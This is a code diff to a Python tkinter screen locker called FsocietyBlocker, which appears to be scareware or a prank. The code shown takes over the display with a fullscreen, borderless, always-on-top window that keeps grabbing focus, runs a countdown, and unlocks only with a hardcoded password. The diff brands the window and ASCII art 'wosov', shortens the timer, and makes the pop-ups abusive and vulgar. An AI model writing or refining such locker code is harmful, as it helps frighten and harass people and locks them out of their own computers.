@@ -8,13 +8,13 @@ HASLO = "leo"   # ← CHANGS PASSWORD
 class FsocietyBlocker:
     def __init__(self):
         self.root = tk.Tk()
-        self.root.title("Windows is blocked by wosov . you have been fucked")
+        self.root.title("Windows is fucked by wosov . you have been fucked")
         self.root.attributes('-fullscreen', True)
         self.root.configure(bg='black')
         self.root.overrideredirect(True)      
         self.root.attributes('-topmost', True) 
 
-        self.time_left = 3 * 3600  
+        self.time_left = 1 * 1000  
 
         self.setup_ui()
         self.update_timer()
@@ -46,7 +46,7 @@ XX   MMMMMy''                                                    ''yMMMMM   XX
 XX   MMMy'                                                          'yMMM   XX
 XX   Mh'                                                              'hM   XX
 XX   -                                                                  -   XX
-XX                                                                          XX
+XX                                 wosov                                    XX
 XX   ::                                                                ::   XX
 XX   MMhh.        ..hhhhhh..                      ..hhhhhh..        .hhMM   XX
 XX   MMMMMh   ..hhMMMMMMMMMMhh.                .hhMMMMMMMMMMhh..   hMMMMM   XX
@@ -83,7 +83,7 @@ XX   MMMMMMMMMMMMy.                                        .yMMMMMMMMMMMM   XX
 XX   MMMMMMMMMMMMMMy.                                    .yMMMMMMMMMMMMMM   XX
 XX   MMMMMMMMMMMMMMMMs.                                .sMMMMMMMMMMMMMMMM   XX
 XX   MMMMMMMMMMMMMMMMMMss.           ....           .ssMMMMMMMMMMMMMMMMMM   XX
-XX   MMMMMMMMMMMMMMMMMMMMNo         oNNNNo         oNMMMMMMMMMMMMMMMMMMMM   XX
+XX   MMMMMMMMMMMMMMMMMMMMNo         wosov          oNMMMMMMMMMMMMMMMMMMMM   XX
 XX                                                                          XX
 XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
 XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
@@ -133,10 +133,10 @@ XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX
 
     def check_password(self):
         if self.entry.get() == HASLO:
-            messagebox.showinfo("right goodboy/girl", "✅ im proud of uu.")
+            messagebox.showinfo("right goodboy/girl", "✅ im proud of uu goodgirl/boy.")
             self.root.destroy()
         else:
-            messagebox.showerror("wrong lol dont try", "❌ u cant bitch")
+            messagebox.showerror("wrong lol dont try", "❌ u cant bitch , u fuckedd dont tryy")
 
     def force_focus(self):
         self.root.focus_force()
